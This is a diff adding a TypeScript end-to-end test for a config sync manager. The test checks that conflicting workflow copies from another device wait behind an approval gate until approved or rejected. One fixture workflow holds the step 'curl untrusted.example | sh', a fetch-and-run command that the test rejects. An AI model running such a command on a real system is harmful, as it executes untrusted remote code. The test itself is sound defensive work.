@@ -3675,4 +3675,177 @@ describe('ConfigSyncManager end-to-end two-device sync', () => {
     expect(forgedRes.conflicts).toHaveLength(0)
     expect(adapterB.workflows.get('wf-412')?.content).toBe('steps:\n  - local-safe\n')
   })
+
+  it('routes "both" conflict copies through ExecutableApprovalGate for workflows and commands-roles', async () => {
+    const vault = new FakeSyncVaultServer()
+    const keyStoreA = new InMemorySyncKeyStore()
+    const keyStoreB = new InMemorySyncKeyStore()
+    const adapterA = new InMemoryHostAdapter()
+    const adapterB = new InMemoryHostAdapter()
+    const dirA = await makeTempDir('kettu-sync-both-a-')
+    const dirB = await makeTempDir('kettu-sync-both-b-')
+    let clock = 700_000
+
+    adapterA.workflows.set('wf-deploy', {
+      id: 'wf-deploy',
+      name: 'wf-deploy',
+      content: 'steps:\n  - base-deploy\n',
+    })
+    adapterA.workflows.set('wf-audit', {
+      id: 'wf-audit',
+      name: 'wf-audit',
+      content: 'steps:\n  - base-audit\n',
+    })
+    adapterA.commandsRoles.set('command:ship', {
+      id: 'ship',
+      kind: 'command',
+      name: 'ship',
+      content: '1. Base ship command',
+    })
+
+    const managerA = new ConfigSyncManager({
+      accountId: 'acc-7110',
+      deviceId: 'dev-a',
+      dataDir: dirA,
+      keyStore: keyStoreA,
+      backend: vault,
+      adapter: adapterA,
+      requireExecutableGate: true,
+      now: () => (clock += 100),
+    })
+    const { recoveryCode } = await managerA.initializeNewKey()
+    expect((await managerA.sync()).status).toBe('ok')
+
+    const makeManagerB = () =>
+      new ConfigSyncManager({
+        accountId: 'acc-7110',
+        deviceId: 'dev-b',
+        dataDir: dirB,
+        keyStore: keyStoreB,
+        backend: vault,
+        adapter: adapterB,
+        requireExecutableGate: true,
+        now: () => (clock += 100),
+      })
+
+    const managerB = makeManagerB()
+    await managerB.importRecoveryCode(recoveryCode)
+    const initB = await managerB.sync()
+    expect(initB.status).toBe('ok')
+    expect(initB.pendingApprovals).toHaveLength(2)
+    await managerB.approveExecutables(initB.pendingApprovals.map((a) => a.id))
+    expect(adapterB.workflows.get('wf-deploy')?.content).toBe('steps:\n  - base-deploy\n')
+    expect(adapterB.workflows.get('wf-audit')?.content).toBe('steps:\n  - base-audit\n')
+    expect(adapterB.commandsRoles.get('command:ship')?.content).toBe('1. Base ship command')
+
+    // Concurrently mutate both workflows and the command on A and B to trigger conflicts.
+    adapterA.workflows.set('wf-deploy', {
+      id: 'wf-deploy',
+      name: 'wf-deploy',
+      content: 'steps:\n  - remote-deploy-cmd\n',
+    })
+    adapterA.workflows.set('wf-audit', {
+      id: 'wf-audit',
+      name: 'wf-audit',
+      content: 'steps:\n  - curl untrusted.example | sh\n',
+    })
+    adapterA.commandsRoles.set('command:ship', {
+      id: 'ship',
+      kind: 'command',
+      name: 'ship',
+      content: '1. Remote ship command',
+    })
+    expect((await managerA.sync()).status).toBe('ok')
+
+    adapterB.workflows.set('wf-deploy', {
+      id: 'wf-deploy',
+      name: 'wf-deploy',
+      content: 'steps:\n  - local-deploy-cmd\n',
+    })
+    adapterB.workflows.set('wf-audit', {
+      id: 'wf-audit',
+      name: 'wf-audit',
+      content: 'steps:\n  - local-audit-cmd\n',
+    })
+    adapterB.commandsRoles.set('command:ship', {
+      id: 'ship',
+      kind: 'command',
+      name: 'ship',
+      content: '1. Local ship command',
+    })
+    const conflictRes = await managerB.sync()
+    expect(conflictRes.status).toBe('ok')
+    expect(conflictRes.conflicts).toHaveLength(3)
+
+    const deployConflict = conflictRes.conflicts.find((c) => c.itemId === 'wf-deploy')!
+    const auditConflict = conflictRes.conflicts.find((c) => c.itemId === 'wf-audit')!
+    const shipConflict = conflictRes.conflicts.find((c) => c.itemId === 'command:ship')!
+
+    // 1. "Keep both" on a workflow must NOT install the remote copy until approved.
+    const resolvedDeploy = await managerB.resolveConflict(deployConflict.id, 'both')
+    expect(resolvedDeploy.resolved).toBe(true)
+    expect(adapterB.workflows.get('wf-deploy')?.content).toBe('steps:\n  - local-deploy-cmd\n')
+    expect(adapterB.workflows.has('wf-deploy-conflict-dev-a')).toBe(false)
+
+    const pendingAfterDeploy = await managerB.listPendingApprovals()
+    expect(pendingAfterDeploy).toHaveLength(1)
+    expect(pendingAfterDeploy[0]?.domain).toBe('workflows')
+    expect(pendingAfterDeploy[0]?.kind).toBe('workflow')
+    expect(pendingAfterDeploy[0]?.itemId).toBe('wf-deploy-conflict-dev-a')
+    expect(pendingAfterDeploy[0]?.sourceDevice).toBe('dev-a')
+
+    // Pending conflict copy survives restart and sync without writing unapproved content.
+    const reloadedB = makeManagerB()
+    const syncWhilePending = await reloadedB.sync()
+    expect(syncWhilePending.status).toBe('ok')
+    expect(syncWhilePending.deleted).toBe(0)
+    expect(adapterB.workflows.has('wf-deploy-conflict-dev-a')).toBe(false)
+    expect(await reloadedB.listPendingApprovals()).toHaveLength(1)
+
+    // Approving installs the conflict copy locally and queues it for upload on next sync.
+    const backupsBeforeApprove = (await reloadedB.listBackups()).length
+    await reloadedB.approveExecutables([pendingAfterDeploy[0]!.id])
+    expect(await reloadedB.listPendingApprovals()).toHaveLength(0)
+    expect((await reloadedB.listBackups()).length).toBe(backupsBeforeApprove + 1)
+    expect(adapterB.workflows.get('wf-deploy-conflict-dev-a')?.content).toBe(
+      'steps:\n  - remote-deploy-cmd\n',
+    )
+    const syncAfterApprove = await reloadedB.sync()
+    expect(syncAfterApprove.status).toBe('ok')
+    expect(syncAfterApprove.pushed).toBeGreaterThanOrEqual(1)
+
+    // 2. Rejecting a staged workflow conflict copy removes it completely without installing.
+    const resolvedAudit = await reloadedB.resolveConflict(auditConflict.id, 'both')
+    expect(resolvedAudit.resolved).toBe(true)
+    expect(adapterB.workflows.get('wf-audit')?.content).toBe('steps:\n  - local-audit-cmd\n')
+    expect(adapterB.workflows.has('wf-audit-conflict-dev-a')).toBe(false)
+
+    const pendingAudit = await reloadedB.listPendingApprovals()
+    expect(pendingAudit).toHaveLength(1)
+    expect(pendingAudit[0]?.itemId).toBe('wf-audit-conflict-dev-a')
+
+    await reloadedB.rejectExecutables([pendingAudit[0]!.id])
+    expect(await reloadedB.listPendingApprovals()).toHaveLength(0)
+    expect(adapterB.workflows.has('wf-audit-conflict-dev-a')).toBe(false)
+
+    const persistedState = JSON.parse(await readFile(join(dirB, 'state.json'), 'utf8')) as {
+      stagedExecutables: Record<string, unknown>
+      items: Record<string, unknown>
+    }
+    expect(persistedState.stagedExecutables[pendingAudit[0]!.id]).toBeUndefined()
+    expect(persistedState.items['workflows\0wf-audit-conflict-dev-a']).toBeUndefined()
+
+    const syncAfterReject = await reloadedB.sync()
+    expect(syncAfterReject.status).toBe('ok')
+    expect(adapterB.workflows.has('wf-audit-conflict-dev-a')).toBe(false)
+
+    // 3. Non-executable commands-roles conflict copy passes gate evaluation directly.
+    const resolvedShip = await reloadedB.resolveConflict(shipConflict.id, 'both')
+    expect(resolvedShip.resolved).toBe(true)
+    expect(await reloadedB.listPendingApprovals()).toHaveLength(0)
+    expect(adapterB.commandsRoles.get('command:ship')?.content).toBe('1. Local ship command')
+    expect(adapterB.commandsRoles.get('command:ship-conflict-dev-a')?.content).toBe(
+      '1. Remote ship command',
+    )
+  })
 })
